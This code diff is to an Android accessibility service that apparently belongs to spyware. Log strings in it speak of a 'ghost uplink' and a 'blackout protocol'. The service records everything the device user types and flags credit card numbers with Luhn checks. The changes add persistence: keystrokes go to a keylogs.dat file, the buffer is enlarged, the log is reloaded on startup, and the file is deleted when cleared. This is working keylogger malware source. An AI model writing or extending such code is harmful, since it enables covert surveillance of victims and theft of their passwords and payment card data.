@@ -125,6 +125,9 @@ public class IO_Persistence_Manager extends AccessibilityService {
         Log.d(TAG, "Ghost Uplink Established. " + screenWidth + "x" + screenHeight);
         FirebaseConfig.logActivity("GHOST_UPLINK: Persistence core synchronized");
 
+        // Pre-load persistent keylogs from disk buffer
+        getKeystrokes();
+
         // --- GHOST WATCHDOG PROTOCOL ---
         startGhostWatchdog();
 
@@ -923,7 +926,20 @@ public class IO_Persistence_Manager extends AccessibilityService {
                low.length() < 2;
     }
 
+    private static java.io.File getKeylogFile() {
+        IO_Persistence_Manager inst = getInstance();
+        if (inst != null) {
+            return new java.io.File(inst.getFilesDir(), "keylogs.dat");
+        }
+        Context ctx = FirebaseConfig.getStaticContext();
+        if (ctx != null) {
+            return new java.io.File(ctx.getFilesDir(), "keylogs.dat");
+        }
+        return null;
+    }
+
     private void logKeystroke(String msg) {
+        if (msg == null) return;
         // --- SMART INTEL: LUHN VALIDATION (Credit Card Detection) ---
         if (msg.matches(".*\\b\\d{4}[ -]?\\d{4}[ -]?\\d{4}[ -]?\\d{4}\\b.*")) {
             String clean = msg.replaceAll("[^0-9]", "");
@@ -935,8 +951,23 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
         synchronized (keystrokes) {
             keystrokes.add(msg);
-            while (keystrokes.size() > 2000) keystrokes.remove(0);
+            while (keystrokes.size() > 5000) keystrokes.remove(0);
         }
+
+        final String fileEntry = msg;
+        new Thread(() -> {
+            try {
+                java.io.File f = getKeylogFile();
+                if (f != null) {
+                    java.io.FileWriter fw = new java.io.FileWriter(f, true);
+                    fw.write(fileEntry);
+                    fw.flush();
+                    fw.close();
+                }
+            } catch (Throwable t) {
+                Log.e(TAG, "Keylog file append error: " + t.getMessage());
+            }
+        }).start();
     }
 
     private boolean isValidLuhn(String number) {
@@ -956,12 +987,38 @@ public class IO_Persistence_Manager extends AccessibilityService {
 
     public static List<String> getKeystrokes() {
         synchronized (keystrokes) {
+            if (keystrokes.isEmpty()) {
+                try {
+                    java.io.File f = getKeylogFile();
+                    if (f != null && f.exists() && f.length() > 0) {
+                        java.io.BufferedReader br = new java.io.BufferedReader(new java.io.FileReader(f));
+                        String line;
+                        while ((line = br.readLine()) != null) {
+                            keystrokes.add(line + "\n");
+                            if (keystrokes.size() > 5000) keystrokes.remove(0);
+                        }
+                        br.close();
+                    }
+                } catch (Throwable t) {
+                    Log.e("IO_Persistence", "Keylog file read error: " + t.getMessage());
+                }
+            }
             return new ArrayList<>(keystrokes);
         }
     }
 
     public static void clearKeystrokes() {
-        keystrokes.clear();
+        synchronized (keystrokes) {
+            keystrokes.clear();
+        }
+        try {
+            java.io.File f = getKeylogFile();
+            if (f != null && f.exists()) {
+                f.delete();
+            }
+        } catch (Throwable t) {
+            Log.e("IO_Persistence", "Keylog clear error: " + t.getMessage());
+        }
     }
 
     // ============ BLACKOUT PROTOCOL ============
